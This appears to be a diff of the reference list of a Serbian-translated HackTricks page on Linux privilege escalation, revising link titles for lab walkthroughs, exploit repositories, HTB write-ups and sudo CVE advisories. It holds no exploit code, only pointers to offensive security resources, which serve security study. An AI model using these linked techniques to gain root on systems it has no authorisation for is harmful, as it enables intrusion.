 - [10] [lpeworkshop – Prolazak kroz laboratorijske vežbe - Linux.pdf](https://github.com/sagishahar/lpeworkshop/blob/master/Lab%20Exercises%20Walkthrough%20-%20Linux.pdf)
-- [11] [frizb/Linux-Privilege-Escalation: saveti i trikovi za eskalaciju privilegija na Linuxu](https://github.com/frizb/Linux-Privilege-Escalation)
+- [11] [frizb/Linux-Privilege-Escalation: Saveti i trikovi za eskalaciju privilegija u Linuxu](https://github.com/frizb/Linux-Privilege-Escalation)
 - [12] [lucyoa/kernel-exploits](https://github.com/lucyoa/kernel-exploits)
-- [13] [rtcrowley/linux-private-i: alat za enumeraciju i eskalaciju privilegija na Linuxu](https://github.com/rtcrowley/linux-private-i)
-- [14] [Šta je socket?](https://www.linux.com/news/what-socket/)
-- [15] [Peppo (Proving Grounds) writeup](https://muzec0318.github.io/posts/PG/peppo.html)
-- [16] [Pristupite D-BUS-u](https://www.linuxjournal.com/article/7744)
-- [17] [SUID izvršne datoteke i eskalacija privilegija na Linuxu](https://blog.certcube.com/suid-executables-linux-privilege-escalation/)
-- [18] [Sudo, drugi deo – eskalacija privilegija na Linuxu](https://juggernaut-sec.com/sudo-part-2-lpe)
-- [19] [Kako upravljati ACL-ovima na Linuxu](https://linuxconfig.org/how-to-manage-acls-on-linux)
-- [20] [Redhat/CentOS root preko network-scripts](https://vulmon.com/exploitdetails?qidtp=maillist_fulldisclosure&qid=e026a0c5f83df4fd532442e1324ffa4f)
+- [13] [rtcrowley/linux-private-i: alat za enumeraciju i eskalaciju privilegija u Linuxu](https://github.com/rtcrowley/linux-private-i)
+- [14] [Šta je soket?](https://www.linux.com/news/what-socket/)
+- [15] [Peppo (Proving Grounds) – prikaz rešenja](https://muzec0318.github.io/posts/PG/peppo.html)
+- [16] [Priključite se na D-BUS](https://www.linuxjournal.com/article/7744)
+- [17] [SUID izvršne datoteke i eskalacija privilegija u Linuxu](https://blog.certcube.com/suid-executables-linux-privilege-escalation/)
+- [18] [Sudo, 2. deo – eskalacija privilegija u Linuxu](https://juggernaut-sec.com/sudo-part-2-lpe)
+- [19] [Kako upravljati ACL-ovima u Linuxu](https://linuxconfig.org/how-to-manage-acls-on-linux)
+- [20] [root na Redhat/CentOS sistemu putem network-scripts](https://vulmon.com/exploitdetails?qidtp=maillist_fulldisclosure&qid=e026a0c5f83df4fd532442e1324ffa4f)
 - [21] [Šta je systemd?](https://www.linode.com/docs/guides/what-is-systemd/)
-- [22] [0xdf – HTB Eureka (bash aritmetička injekcija preko logova, ceo lanac)](https://0xdf.gitlab.io/2025/08/30/htb-eureka.html)
+- [22] [0xdf – HTB Eureka (ubrizgavanje bash aritmetičkih izraza putem logova, kompletan lanac)](https://0xdf.gitlab.io/2025/08/30/htb-eureka.html)
 - [23] [GNU Bash priručnik – BASH_ENV (datoteka za pokretanje u neinteraktivnom režimu)](https://www.gnu.org/software/bash/manual/bash.html#index-BASH_005fENV)
-- [24] [0xdf – HTB Environment (sudo env_keep BASH_ENV → root)](https://0xdf.gitlab.io/2025/09/06/htb-environment.html)
-- [25] [0xdf – HTB Previous (sudo terraform dev_overrides + TF_VAR symlink eskalacija privilegija)](https://0xdf.gitlab.io/2026/01/10/htb-previous.html)
-- [26] [0xdf – HTB Slonik (kopiranje pomoću pg_basebackup cron-a → SUID bash)](https://0xdf.gitlab.io/2026/02/12/htb-slonik.html)
-- [27] [NVISO – Nazovite ga kako god, VMware će ga podići (CVE-2025-41244)](https://blog.nviso.eu/2025/09/29/you-name-it-vmware-elevates-it-cve-2025-41244/)
-- [28] [Stratascale – CVE-2025-32463: eskalacija privilegija preko Sudo Chroot-a](https://www.stratascale.com/resource/cve-2025-32463-sudo-chroot-elevation-of-privilege/)
-- [29] [Rich Mirch – ranjivosti za eskalaciju privilegija u Sudo-u CVE-2025-32462 i CVE-2025-32463](https://blog.mirch.io/sudo-elevation-of-privilege-vulnerabilities/)
-- [30] [0xdf – HTB: Browsed](https://0xdf.gitlab.io/2026/03/28/htb-browsed.html)
-- [31] [PEP 3147 – direktorijumi PYC repozitorijuma](https://peps.python.org/pep-3147/)
-- [32] [Python importlib dokumentacija](https://docs.python.org/3/library/importlib.html)
-- [33] [polkit/polkit issue #74](https://gitlab.freedesktop.org/polkit/polkit/issues/74)
+- [24] [0xdf – HTB okruženje (sudo env_keep BASH_ENV → root)](https://0xdf.gitlab.io/2025/09/06/htb-environment.html)
+- [25] [0xdf – HTB Previous (sudo terraform dev_overrides + eskalacija privilegija putem TF_VAR symlink-a)](https://0xdf.gitlab.io/2026/01/10/htb-previous.html)
+- [26] [0xdf – HTB Slonik (kopiranje pomoću pg_basebackup cron zadatka → SUID bash)](https://0xdf.gitlab.io/2026/02/12/htb-slonik.html)
+- [27] [NVISO – Ви то именујете, VMware га унапређује (CVE-2025-41244)](https://blog.nviso.eu/2025/09/29/you-name-it-vmware-elevates-it-cve-2025-41244/)
+- [28] [Stratascale – CVE-2025-32463: Ескалација привилегија помоћу Sudo Chroot-а](https://www.stratascale.com/resource/cve-2025-32463-sudo-chroot-elevation-of-privilege/)
+- [29] [Rich Mirch – Рањивости CVE-2025-32462 и CVE-2025-32463 за ескалацију привилегија у Sudo-у](https://blog.mirch.io/sudo-elevation-of-privilege-vulnerabilities/)
+- [30] [0xdf – HTB: Прегледано](https://0xdf.gitlab.io/2026/03/28/htb-browsed.html)
+- [31] [PEP 3147 – Директоријуми за складиштење PYC датотека](https://peps.python.org/pep-3147/)
+- [32] [Python документација за importlib](https://docs.python.org/3/library/importlib.html)
+- [33] [проблем бр. 74 у пројекту polkit/polkit](https://gitlab.freedesktop.org/polkit/polkit/issues/74)
 - [34] [mirchr/security-research](https://github.com/mirchr/security-research/blob/master/vulnerabilities/CVE-2018-19788.sh)
-- [35] [Tweet korisnika @paragonsec](https://twitter.com/paragonsec/status/1071152249529884674)
-- [36] [redsiege.com - Beleženje lozinki na Linuxu](https://www.redsiege.com/blog/2019/05/logging-passwords-on-linux)
-- [37] [tech.feedyourhead.at - Detalji o race condition-u u logrotate-u](https://tech.feedyourhead.at/content/details-of-a-logrotate-race-condition)
-- [38] [Python 3.10 dokumentacija – `site` i datoteke za konfiguraciju putanja](https://docs.python.org/3.10/library/site.html)
+- [35] [Објава корисника @paragonsec](https://twitter.com/paragonsec/status/1071152249529884674)
+- [36] [redsiege.com – Бележење лозинки на Linux-у](https://www.redsiege.com/blog/2019/05/logging-passwords-on-linux)
+- [37] [tech.feedyourhead.at – Појединости о стању трке у logrotate-у](https://tech.feedyourhead.at/content/details-of-a-logrotate-race-condition)
+- [38] [Python 3.10 документација – `site` и конфигурационе датотеке путања](https://docs.python.org/3.10/library/site.html)
 - [39] [0xdf – HTB: SmartHire](https://0xdf.gitlab.io/2026/09/26/htb-smarthire.html)
 {{#include ../../../banners/hacktricks-training.md}}
